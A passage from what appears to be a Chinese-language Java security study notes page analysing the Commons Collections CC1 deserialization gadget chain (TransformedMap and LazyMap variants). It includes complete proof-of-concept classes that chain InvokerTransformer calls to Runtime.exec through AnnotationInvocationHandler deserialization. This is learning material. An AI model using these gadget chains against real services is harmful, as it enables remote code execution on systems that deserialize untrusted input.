51);background-color:rgb(247, 247, 247);&quot;&gt;TransformedMap&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;中&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;MapEntry&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;的&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;setValue&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法，从而也就触发了&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;transform&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;方法，完成了整个攻击链的调用。&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772887280083-fca3f4d7-aaa4-4a7e-9cf9-e822faf89cc6.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"><code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;memberValues&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;的值就是我们在创建&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;AnnotationInvocationHandler&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);"&gt;时传入的带有恶意攻击链的&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;TransformedMap&lt;/font&gt;</code></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">for (Map.Entry&lt;String, Object&gt; memberValue : memberValues.entrySet()) {
+    String name = memberValue.getKey();
+    Class&lt;?&gt; memberType = memberTypes.get(name);
+    if (memberType != null) {  // i.e. member still exists
+        Object value = memberValue.getValue();
+        if (!(memberType.isInstance(value) ||
+              value instanceof ExceptionProxy)) {
+            memberValue.setValue(
+                new AnnotationTypeMismatchExceptionProxy(
+                    value.getClass() + &quot;[&quot; + value + &quot;]&quot;).setMember(
+                        annotationType.members().get(name)));
+        }
+    }
+}</code></pre></figure>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772888301778-05776f98-c5aa-405d-be7e-fc24f5ff5313.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>要进入setValue逻辑，必须使memberType不为null且必须是注解类型，同时要使Map中的key必须是这个注解里定义的方法名，type是<code>&lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&gt;AnnotationInvocationHandler&lt;/font&gt;</code>&lt;font style="color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);"&gt;实例化时传入的，所以我们只需要让type为注解类型，且Map的Key是这个注解有的方法，Target注解就非常合适&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772888876839-84934e31-f589-42dc-bc83-0e46c19f68f5.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<font style="color:rgb(51, 51, 51);">既然利用</font>`<font style="background-color:rgb(247, 247, 247);">AnnotationInvocationHandler</font>`<font style="color:rgb(51, 51, 51);">类我们可以实现反序列化</font>`<font style="background-color:rgb(247, 247, 247);">RCE</font>`<font style="color:rgb(51, 51, 51);">，那么在序列化</font>`<font style="background-color:rgb(247, 247, 247);">AnnotationInvocationHandler</font>`<font style="color:rgb(51, 51, 51);">对象的时候传入我们精心构建的包含了恶意攻击链的</font>`<font style="background-color:rgb(247, 247, 247);">TransformedMap</font>`<font style="color:rgb(51, 51, 51);">对象的序列化字节数组给远程服务，对方在反序列化</font>`<font style="background-color:rgb(247, 247, 247);">AnnotationInvocationHandler</font>`<font style="color:rgb(51, 51, 51);">类的时候就会触发整个恶意的攻击链，从而也就实现了远程命令执行了。</font>
+<h3 id="ltfont-stylecolorrgb51-51-51gt完整pocltfontgt">&lt;font style="color:rgb(51, 51, 51);"&gt;完整poc&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb51-51-51gt完整pocltfontgt" aria-hidden="true">#</a></h3>
+<font style="color:rgb(51, 51, 51);">因为</font>`<font style="background-color:rgb(247, 247, 247);">sun.reflect.annotation.AnnotationInvocationHandler</font>`<font style="color:rgb(51, 51, 51);">是一个内部API专用的类，在外部我们无法通过类名创建出</font>`<font style="background-color:rgb(247, 247, 247);">AnnotationInvocationHandler</font>`<font style="color:rgb(51, 51, 51);">类实例，所以我们需要通过反射的方式创建出</font>`<font style="background-color:rgb(247, 247, 247);">AnnotationInvocationHandler</font>`<font style="color:rgb(51, 51, 51);">对象</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772888749903-421e291d-90a5-4d12-943c-c7d16f7d9368.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">package moon5.fun.sec.deser.cc1;
+
+import org.apache.commons.collections.Transformer;
+import org.apache.commons.collections.functors.ChainedTransformer;
+import org.apache.commons.collections.functors.ConstantTransformer;
+import org.apache.commons.collections.functors.InvokerTransformer;
+import org.apache.commons.collections.map.TransformedMap;
+
+import java.io.ByteArrayInputStream;
+import java.io.ByteArrayOutputStream;
+import java.io.ObjectInputStream;
+import java.io.ObjectOutputStream;
+import java.lang.annotation.Target;
+import java.lang.reflect.Constructor;
+import java.lang.reflect.Method;
+import java.util.HashMap;
+import java.util.Map;
+
+public class TestCc1 {
+
+    public static void main(String[] args) throws Exception {
+        Transformer[] transformers = new Transformer[] {
+            new ConstantTransformer(Runtime.class),
+            new InvokerTransformer(
+                    &quot;getMethod&quot;,
+                    new Class[]{String.class, Class[].class},
+                    new Object[]{&quot;getRuntime&quot;,null}
+            ),
+            new InvokerTransformer(
+                    &quot;invoke&quot;,
+                    new Class[]{Object.class, Object[].class},
+                    new Object[]{null, null}
+            ),
+            new InvokerTransformer(
+                    &quot;exec&quot;,
+                    new Class[]{String.class},
+                    new Object[]{&quot;calc&quot;}
+            )
+        };
+
+        ChainedTransformer chainedTransformer = new ChainedTransformer(transformers);
+
+        HashMap&lt;Object, Object&gt; hashMap = new HashMap&lt;&gt;();
+        //保证entrySet有值，map的key名称必须对应创建AnnotationInvocationHandler时使用的注解方法名
+        hashMap.put(&quot;value&quot;,&quot;value&quot;);
+        Map&lt;String, Object&gt; transformeMap = TransformedMap.decorate(hashMap, null, chainedTransformer);
+
+        //使用forName来获取class对象
+        Class&lt;?&gt; aClass = Class.forName(&quot;sun.reflect.annotation.AnnotationInvocationHandler&quot;);
+        //获取构造方法
+        Constructor&lt;?&gt; declaredConstructor = aClass.getDeclaredConstructor(Class.class, Map.class);
+        //设置访问权限
+        declaredConstructor.setAccessible(true);
+        //创建含有恶意攻击链(transformedMap)的AnnotationInvocationHandler类实例
+        Object obj = declaredConstructor.newInstance(Target.class, transformeMap);
+
+        //序列化对象
+        byte[] serialBytes = serial(obj);
+
+        //模拟反序列化
+        unSerial(serialBytes);
+    }
+
+    //序列化方法
+    private static byte[] serial(Object obj) throws Exception {
+
+        //用于存储序列化二进制数据流
+        ByteArrayOutputStream bos = new ByteArrayOutputStream();
+        //创建序列化输出流对象
+        ObjectOutputStream os = new ObjectOutputStream(bos);
+
+        os.writeObject(obj);
+        os.flush();
+        os.close();
+
+        //返回二进制数组
+        return bos.toByteArray();
+    }
+
+    private static void unSerial(byte[] bytes) throws Exception {
+
+        //创建二进制输入流对象
+        ByteArrayInputStream bis = new ByteArrayInputStream(bytes);
+        //创建Java对象输入流对象
+        ObjectInputStream ois = new ObjectInputStream(bis);
+
+        //进行反序列化，并关闭输入流
+        ois.readObject();
+        ois.close();
+    }
+
+}</code></pre></figure>
+<h3 id="反序列化调用链">反序列化调用链<a class="anchor" href="#反序列化调用链" aria-hidden="true">#</a></h3>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1773911070940-34a4fa71-f28a-4747-933e-c93a1cf1ce8a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">AnnotationInvocationHandler.readObject()	 			-&gt;
+    TransformedMap.setValue()	  						-&gt;
+        TransformedMap.checkSetValue()  				-&gt;
+            TransformedMap.transform()					-&gt;
+                ChainedTransformer.transform()  		-&gt;
+                    ConstantTransformer.transform()		-&gt;
+                    InvokerTransformer.transform()		-&gt;
+                        getMethod()						-&gt;
+                    InvokerTransformer.transform()		-&gt;
+                        getRuntime()					-&gt;
+                    InvokerTransformer.transform()		-&gt;
+                        Runtime.exec()					-&gt;</code></pre></figure>
+<h2 id="流程总结">流程总结<a class="anchor" href="#流程总结" aria-hidden="true">#</a></h2>
+<p>通过ConstantTransformer获取Runtime的class实例，再通过Invokertransformer反射调用最终执行exec，利用ChainedTransformer将命令执行链统合成一个Transform数组</p>
+<p>利用TransformedMap#decorate方法实例化TransformedMap类，赋值一个HashMap数组和恶意执行链</p>
+<p>TransformedMap.checkSetValue()方法会调用transform方法</p>
+<p>AbstracInputCheckedMapDecorator#MapEntry.setValue()方法调用了checkSetValue</p>
+<p>最终链尾是AnnotationInvocationHandler.readObject方法，调用到了setValue方法</p>
+<p>注意：要走到setValue方法需要绕过两个if判断</p>
+<p>1：确保memberType不为空，初始化AnnotationInvocationHandler时给type值传入一个注解类即可</p>
+<p>2：确保ype字段这个注解类中的成员方法包含传入的HashMap的Key值</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774518872933-aa4ec5c5-917d-4362-9535-c56f51f8ba95.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h1 id="lazymap利用链">LazyMap利用链<a class="anchor" href="#lazymap利用链" aria-hidden="true">#</a></h1>
+<p>LazyMap链和TransformedMap链都是利用<code>&lt;font style=&quot;color:rgb(199, 37, 78);background-color:rgb(249, 242, 244);&quot;&gt;InvokerTransformer.transform&lt;/font&gt;</code>&lt;font style="color:rgb(77, 77, 77);"&gt;，后续的调用方法不同。&lt;/font&gt;</p>
+<font style="color:rgb(77, 77, 77);">一个通过TransformedMap的cheakvalue方法，这个则是利用Lazymap的get方法</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772962478678-0db73e80-330c-411c-bdc9-2b44aa130622.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><strong>TransformedMap</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">Transformer[] transformers = new Transformer[] {
+        new ConstantTransformer(Runtime.class),
+        new InvokerTransformer(
+                &quot;getMethod&quot;,
+                new Class[]{String.class, Class[].class},
+                new Object[]{&quot;getRuntime&quot;,null}
+        ),
+        new InvokerTransformer(
+                &quot;invoke&quot;,
+                new Class[]{Object.class,Object[].class},
+                new Object[]{null, null}
+        ),
+        new InvokerTransformer(
+                &quot;exec&quot;,
+                new Class[]{String.class},
+                new Object[]{&quot;calc&quot;}
+        )
+};
+
+Map&lt;Object, Object&gt; hashMap = new HashMap&lt;&gt;();
+hashMap.put(&quot;value&quot;, &quot;value&quot;);
+ChainedTransformer chainedTransformer = new ChainedTransformer(transformers);
+Map decorate = TransformedMap.decorate(hashMap, null, chainedTransformer);
+decorate.put(&quot;123&quot;, &quot;123&quot;);</code></pre></figure>
+<p><strong>LazyMap</strong></p>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">Transformer[] transformers = new Transformer[] {
+        new ConstantTransformer(Runtime.class),
+        new InvokerTransformer(
+                &quot;getMethod&quot;,
+                new Class[]{String.class, Class[].class},
+                new Object[]{&quot;getRuntime&quot;,null}
+        ),
+        new InvokerTransformer(
+                &quot;invoke&quot;,
+                new Class[]{Object.class,Object[].class},
+                new Object[]{null, null}
+        ),
+        new InvokerTransformer(
+                &quot;exec&quot;,
+                new Class[]{String.class},
+                new Object[]{&quot;calc&quot;}
+        )
+};
+
+Map&lt;Object, Object&gt; hashMap = new HashMap&lt;&gt;();
+ChainedTransformer chainedTransformer = new ChainedTransformer(transformers);
+hahsMao.put(&quot;test1&quot;, &quot;test1&quot;);
+Map decorate = LazyMap.decorate(hashMap, chainedTransformer);
+//需要获取一个不存在的key
+decorate.get(&quot;value&quot;);</code></pre></figure>
+<h2 id="利用链分析-1">利用链分析<a class="anchor" href="#利用链分析-1" aria-hidden="true">#</a></h2>
+<p><strong>TransformedMap#put</strong></p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772963121018-e263d94d-6c81-4de7-b08e-60baeb188a0a.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p><strong>LazyMap#get</strong></p>
+<font style="color:rgb(31, 35, 40);">LazyMap 的作用是“懒加载”，在get找不到值的时候，它会调用 factory.transform 方法去获取一个值</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772963154600-4778a7b2-2087-4455-b7db-20cf7060b772.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这两个方法的区别不大，<strong>TransformedMap</strong>通过put或setValue修改Map来触发，而LazyMap必须通过get()且Key不存在</p>
+<p>现在需要解决的是如何在readObject的时候触发到get方法，&lt;font style="color:rgb(31, 35, 40);"&gt;其实在&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);&quot;&gt;AnnotationInvocationHandler&lt;/font&gt;</code>&lt;font style="color:rgb(31, 35, 40);"&gt;类的&lt;/font&gt;<code>&lt;font style=&quot;color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);&quot;&gt;invoke&lt;/font&gt;</code>&lt;font style="color:rgb(31, 35, 40);"&gt;方法有调用到get&lt;/font&gt;</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772964237780-1e4521b8-1d17-487f-8c92-32dd7d9d7a96.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>这里可以看到调用除了toString，hashCode，annotationType方法外的其他方法都会调用到get方法，且memberValues可控</p>
+<font style="color:rgb(31, 35, 40);">因此不难想到将LazyMap用</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">Proxy</font>`<font style="color:rgb(31, 35, 40);">进行代理，那么在</font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">readObject</font>`<font style="color:rgb(31, 35, 40);">的时候，只要调用任意方法，就会进入到 </font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">AnnotationInvocationHandler#invoke</font>`<font style="color:rgb(31, 35, 40);"> 方法中，进而触发我们的 </font>`<font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);">LazyMap#get</font>`
+<font style="color:rgb(31, 35, 40);">刚好在readObject中有个for循环中存在memberValues.entrySet()并且这里的memberValues参数可控，当我们传入的值为Map时，就是个标准的动态代理，memberValue.getKey()变为了Map.entrySet(),这里的invoke方法正常执行，并且还绕过了invoke方法的过滤</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772964869158-9d13bac4-f3af-4847-b6d8-6ff83bdd87c1.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<h2 id="ltfont-stylecolorrgb31-35-40background-colorrgba129-139-152-012gt完整pocltfontgt">&lt;font style="color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);"&gt;完整poc&lt;/font&gt;<a class="anchor" href="#ltfont-stylecolorrgb31-35-40background-colorrgba129-139-152-012gt完整pocltfontgt" aria-hidden="true">#</a></h2>
+<figure class="code-block" data-lang="java"><figcaption><span class="code-lang">java</span><button class="code-copy" type="button" aria-label="复制代码">复制</button></figcaption><pre><code class="language-java">import org.apache.commons.collections.Transformer;
+import org.apache.commons.collections.functors.ChainedTransformer;
+import org.apache.commons.collections.functors.ConstantTransformer;
+import org.apache.commons.collections.functors.InvokerTransformer;
+import org.apache.commons.collections.map.LazyMap;
+import org.apache.commons.collections.map.TransformedMap;
+
+import java.io.*;
+import java.lang.annotation.Target;
+import java.lang.reflect.Constructor;
+import java.lang.reflect.InvocationHandler;
+import java.lang.reflect.Proxy;
+import java.util.HashMap;
+import java.util.Map;
+
+public class TestLazyMap {
+
+    public static void main(String[] args) throws Exception {
+
+        Transformer[] transformers = new Transformer[] {
+                new ConstantTransformer(Runtime.class),
+                new InvokerTransformer(
+                        &quot;getMethod&quot;,
+                        new Class[]{String.class, Class[].class},
+                        new Object[]{&quot;getRuntime&quot;,null}
+                ),
+                new InvokerTransformer(
+                        &quot;invoke&quot;,
+                        new Class[]{Object.class,Object[].class},
+                        new Object[]{null, null}
+                ),
+                new InvokerTransformer(
+                        &quot;exec&quot;,
+                        new Class[]{String.class},
+                        new Object[]{&quot;calc&quot;}
+                )
+        };
+
+        Map&lt;Object, Object&gt; hashMap = new HashMap&lt;&gt;();
+        ChainedTransformer chainedTransformer = new ChainedTransformer(transformers);
+        Map&lt;Object, Object&gt; lazyMap = LazyMap.decorate(hashMap, chainedTransformer);
+
+        Class&lt;?&gt; clazz = Class.forName(&quot;sun.reflect.annotation.AnnotationInvocationHandler&quot;);
+        Constructor&lt;?&gt; constructor = clazz.getDeclaredConstructor(Class.class, Map.class);
+        constructor.setAccessible(true);
+
+        //创建动态代理处理器，传入恶意map
+        InvocationHandler handler1 = (InvocationHandler) constructor.newInstance(Target.class, lazyMap);
+        //创建动态代理类
+        Map ProxyMap = (Map) Proxy.newProxyInstance(
+                Map.class.getClassLoader(),
+                lazyMap.getClass().getInterfaces(),
+                handler1
+        );
+        //实例化AnnotationInvocationHandler类，用于触发反序列化
+        InvocationHandler handler2 = (InvocationHandler) constructor.newInstance(Target.class, ProxyMap);
+
+        byte[] bytes = serial(handler2);
+        unSerial(bytes);
+
+    }
+
+    private static byte[] serial(Object obj) throws Exception {
+        ByteArrayOutputStream bos = new ByteArrayOutputStream();
+        ObjectOutputStream os = new ObjectOutputStream(bos);
+        os.writeObject(obj);
+
+        os.flush();
+        os.close();
+
+        return bos.toByteArray();
+    }
+
+    private static void unSerial(byte[] bytes) throws Exception {
+        ByteArrayInputStream bis = new ByteArrayInputStream(bytes);
+        ObjectInputStream ois = new ObjectInputStream(bis);
+        ois.readObject();
+    }
+}</code></pre></figure>
+<h2 id="攻击链路复盘">攻击链路复盘<a class="anchor" href="#攻击链路复盘" aria-hidden="true">#</a></h2>
+<p><strong>第一步：触发readObject</strong></p>
+<p>unSerial(bytes)，恢复了最外层的对象，也就是handler2，这是一个AnnotationInvocationHandler，并设置了它的memberValues为proxyMap</p>
+<p>触发<strong>handler2</strong> 的 readObject() 方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772970765263-a78f3824-639c-46d8-bcf2-635a3080e81e.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>handler2 调用了<strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;memberValues.entrySet()&lt;/font&gt;</strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;，也就是&lt;/font&gt; <strong>proxyMap.entrySet()</strong></p>
+<p><strong>第二步：动态代理</strong></p>
+<p>因为 proxyMap 是一个动态代理对象，所以调用它的 .entrySet() 方法，会被<strong>拦截</strong>。  <br>
+系统会自动跳转到 <strong>handler1</strong>（中间层）的 invoke 方法。</p>
+<p>handler1在处理代理请求时，最终会调用内部的<strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;memberValues.get(member)，&lt;/font&gt;</strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;也就是&lt;/font&gt;<strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;lazyMap.get()&lt;/font&gt;</strong></p>
+<p>handler1的<strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;memberValues&lt;/font&gt;</strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;被设置成了lazyMap&lt;/font&gt;</p>
+<p><strong>&lt;font style="color:#080808;background-color:#ffffff;"&gt;第三步：触发恶意代码&lt;/font&gt;</strong></p>
+<font style="color:#080808;background-color:#ffffff;">代码执行到了 lazymap.get()。</font>
+<font style="color:#080808;background-color:#ffffff;">因为LazyMap的特性，如果Key不存在，它就好调用transform去生成值</font>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1772971395210-957a1d48-7f3d-44a5-9563-78f275f19263.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+<p>最终：</p>
+<ul><li>LazyMap 发现 key 不存在。</li><li>调用 ChainedTransformer.transform()。</li><li>执行 Runtime.exec("calc")。</li></ul>
+<h2 id="流程总结-1">流程总结<a class="anchor" href="#流程总结-1" aria-hidden="true">#</a></h2>
+<p>恶意命令执行链和TransformedMap链是一样的</p>
+<p>LazyMap链是利用LazyMap.get()方法触发的</p>
+<p>AnncationInvocationHandler的invoke方法调用了get方法</p>
+<p>利用动态代理来代理LazyMap</p>
+<p>AnncationInvocationHandler的readObject方法中调用memberValues.entrySet()，当memberValues为lazyMap的时候，通过动态代理触发invoke方法和其中的get方法</p>
+<p><img src="https://cdn.nlark.com/yuque/0/2026/png/56615711/1774528283410-4048dfc0-1168-4088-a32f-54e1f1c0d59f.png" alt="" loading="lazy" decoding="async" referrerpolicy="no-referrer"></p>
+  </div>
+  <div class="pager"><a class="pager-item prev" href="nqm2g2ga7aplry10.html"><span>← 更新一篇</span><b>cc2</b></a><a class="pager-item next" href="egul9z0qtg0gzd65.html"><span>更早一篇 →</span><b>cc5</b></a></div>
+</article>
+<aside class="toc-wrap"><div class="toc" id="toc"><p class="toc-title">本页目录</p><ul><li class="toc-l2"><a href="#依赖">依赖</a></li><li class="toc-l2"><a href="#jdk源码">JDK源码</a></li><li class="toc-l2"><a href="#关键类">关键类</a></li><li class="toc-l3"><a href="#ltfont-stylecolor080808background-colorffffffgtinvokertransformerltfontgt">&amp;lt;font style=&quot;color:#080808;background-color:#ffffff;&quot;&amp;gt;InvokerTransformer&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#ltfont-stylecolor080808background-colorffffffgtconstanttransformerltfontgt">&amp;lt;font style=&quot;color:#080808;background-color:#ffffff;&quot;&amp;gt;ConstantTransformer&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#ltfont-stylecolor080808background-colorffffffgtchainedtransformerltfontgt">&amp;lt;font style=&quot;color:#080808;background-color:#ffffff;&quot;&amp;gt;ChainedTransformer&amp;lt;/font&amp;gt;</a></li><li class="toc-l2"><a href="#利用链分析">利用链分析</a></li><li class="toc-l3"><a href="#找到执行点">找到执行点</a></li><li class="toc-l3"><a href="#ltfont-stylecolor080808background-colorffffffgttransformedmapchecksetvalueltfontgt">&amp;lt;font style=&quot;color:#080808;background-color:#ffffff;&quot;&amp;gt;TransformedMap#checkSetValue&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#ltfont-stylecolor080808background-colorffffffgtsetvalueltfontgt">&amp;lt;font style=&quot;color:#080808;background-color:#ffffff;&quot;&amp;gt;setValue&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#ltfont-stylecolorrgb51-51-51background-colorrgb247-247-247gtannotationinvocationhandlerltfontgt">&amp;lt;font style=&quot;color:rgb(51, 51, 51);background-color:rgb(247, 247, 247);&quot;&amp;gt;AnnotationInvocationHandler&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#ltfont-stylecolorrgb51-51-51gt完整pocltfontgt">&amp;lt;font style=&quot;color:rgb(51, 51, 51);&quot;&amp;gt;完整poc&amp;lt;/font&amp;gt;</a></li><li class="toc-l3"><a href="#反序列化调用链">反序列化调用链</a></li><li class="toc-l2"><a href="#流程总结">流程总结</a></li><li class="toc-l2"><a href="#利用链分析-1">利用链分析</a></li><li class="toc-l2"><a href="#ltfont-stylecolorrgb31-35-40background-colorrgba129-139-152-012gt完整pocltfontgt">&amp;lt;font style=&quot;color:rgb(31, 35, 40);background-color:rgba(129, 139, 152, 0.12);&quot;&amp;gt;完整poc&amp;lt;/font&amp;gt;</a></li><li class="toc-l2"><a href="#攻击链路复盘">攻击链路复盘</a></li><li class="toc-l2"><a href="#流程总结-1">流程总结</a></li></ul><a class="toc-top" href="#top">↑ 回到顶部</a></div></aside>
+</main>
+<footer class="footer">
+  <div class="footer-wave" aria-hidden="true">
+    <svg viewBox="0 0 1440 60" preserveAspectRatio="none"><path d="M0,32 C240,4 420,56 700,34 C960,14 1180,54 1440,26 L1440,60 L0,60 Z"/></svg>
+  </div>
+  <div class="footer-inner">
+    <div class="footer-brand">
+      <span class="brand-mark"><svg viewBox="0 0 32 32" width="26" height="26" aria-hidden="true"><defs><linearGradient id="lg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#3aa9f0"/><stop offset="1" stop-color="#ff7fb0"/></linearGradient></defs><path d="M9.2 14 7.4 7.2l6.4 3.6zM22.8 14l1.8-6.8-6.4 3.6z" fill="url(#lg)"/><path d="M16 10.6c-4.8 0-7.9 3.2-7.9 7.3 0 4 3.5 6.7 7.9 6.7s7.9-2.7 7.9-6.7c0-4.1-3.1-7.3-7.9-7.3z" fill="url(#lg)"/><circle cx="13.1" cy="17.6" r="2.2" fill="#fff"/><circle cx="18.9" cy="17.6" r="2.2" fill="#fff"/><circle cx="13.1" cy="18.1" r="1.1" fill="#161d33"/><circle cx="18.9" cy="18.1" r="1.1" fill="#161d33"/><path d="M16 20.6l.9 1.1-.9 1.1-.9-1.1z" fill="#fff"/></svg></span>
+      <div><b>月笔记</b><p>moon 的 Java 安全学习笔记：反序列化、利用链、代码审计、内存马、RASP 与 Web 安全实战。</p></div>
+    </div>
+    <div class="footer-links">
+      <a href="../notes/index.html">全部笔记</a>
+      <a href="../about.html">关于本站</a>
+      <a href="https://www.yuque.com/jiangyueshi-xoot8/eptvim" target="_blank" rel="noopener noreferrer">语雀原站 ↗</a>
+      <a href="../feed.xml">RSS</a>
+    </div>
+    <p class="footer-meta">© 2026 moon · 由 <code>build.py</code> 生成 · 笔记同步自语雀</p>
+  </div>
+  <div class="footer-cat" aria-hidden="true">
+  <svg viewBox="0 0 132 104">
+    <defs>
+      <linearGradient id="fcf" x1="0" y1="0" x2="0.8" y2="1">
+        <stop offset="0" stop-color="#2b3155"/><stop offset="1" stop-color="#12162c"/>
+      </linearGradient>
+    </defs>
+    <path d="M36 46 27 14l26 12z" fill="url(#fcf)"/>
+    <path d="M96 46 105 14 79 26z" fill="url(#fcf)"/>
+    <path d="M38 43 33 22l18 9z" fill="#ff9cc0"/>
+    <path d="M94 43 99 22 81 31z" fill="#ff9cc0"/>
+    <path d="M66 26c-24 0-41 17-41 38 0 21 18 34 41 34s41-13 41-34c0-21-17-38-41-38z" fill="url(#fcf)"/>
+    <g class="fc-eyes">
+      <ellipse cx="49" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="83" cy="60" rx="10.5" ry="11.5" fill="#fff"/>
+      <ellipse cx="49" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <ellipse cx="83" cy="62" rx="6.4" ry="7.4" fill="#1b2038"/>
+      <circle cx="51.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+      <circle cx="85.6" cy="57.4" r="2.3" fill="#dff4ff"/>
+    </g>
+    <circle cx="31" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <circle cx="101" cy="76" r="6" fill="#ff8fc0" opacity=".45"/>
+    <path d="M66 74l4.2 3.6-4.2 3.6-4.2-3.6z" fill="#ff7fb0"/>
+    <path d="M28 68H16M30 76l-11 3M104 68h12M102 76l11 3" fill="none" stroke="#4a5074" stroke-width="2" stroke-linecap="round"/>
+    <ellipse cx="50" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+    <ellipse cx="82" cy="97" rx="12" ry="6" fill="#1a1f39"/>
+  </svg>
+</div>
+</footer>
+<button class="to-top" id="toTop" type="button" aria-label="回到顶部">↑</button>
+<div class="search-modal" id="searchModal" hidden>
+  <div class="sm-backdrop" data-search-close></div>
+  <div class="sm-panel" role="dialog" aria-modal="true" aria-label="站内搜索">
+    <div class="sm-input-row">
+      <span class="sm-icon"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round"><circle cx="11" cy="11" r="6.5"/><path d="M16 16l4 4"/></svg></span>
+      <input id="searchInput" type="text" placeholder="搜索标题、分类或正文…" autocomplete="off" spellcheck="false">
+      <kbd>Esc</kbd>
+    </div>
+    <div class="sm-results" id="searchResults"></div>
+    <div class="sm-foot"><span><kbd>↑</kbd><kbd>↓</kbd> 选择</span><span><kbd>Enter</kbd> 打开</span><span id="searchHint">全文检索</span></div>
+  </div>
+</div>
+<script src="../assets/app.js" defer></script>
+</body>
+</html>
